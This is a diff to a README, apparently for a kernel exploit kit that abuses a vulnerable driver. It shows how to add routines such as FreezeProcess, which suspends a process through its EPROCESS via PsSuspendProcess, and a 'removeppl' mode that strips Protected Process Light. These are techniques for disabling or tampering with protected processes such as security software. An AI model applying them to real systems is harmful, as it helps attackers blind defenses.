@@ -32,7 +32,7 @@ Current example of either, but there are many in those folders.
 Review remap.cpp, and add a new function to execute your call. Then edit remap.h to add your new function, and call it from ropkit.cpp. In the below example, I call pssuspendprocess with the argument as the eprocess struccture I want to suspend. 
 
 ```
-void FreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
+void Kit::FreezeProcess(UINT64 pid) {
     UINT64 target_eprocess = getprocessbypid(driver, pid, offsets);
 
     // pass eprocess as argument 1 for psresume/suspend. 
@@ -45,4 +45,19 @@ void FreezeProcess(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& of
         printf("[-] Failed. ntstatus: 0x%08X\n", status);
     }
 }
+```
+
+# Adding new exploits
+This project uses OOP to pass down offsets and the vulnerable driver into all functions. 
+
+Add a new function in kit.h under public like so: `void removeppl(UINT64 pid);`
+
+Then add a new cpp file under the exploits filter, and define the function.
+
+Call it in the main.cpp, adding an if else like so. 
+```
+        else if (mode == "ppl" && argc == 3) {
+            UINT64 pid = stoi(argv[2]);
+            ExploitKit->removeppl(pid);
+        }
 ```
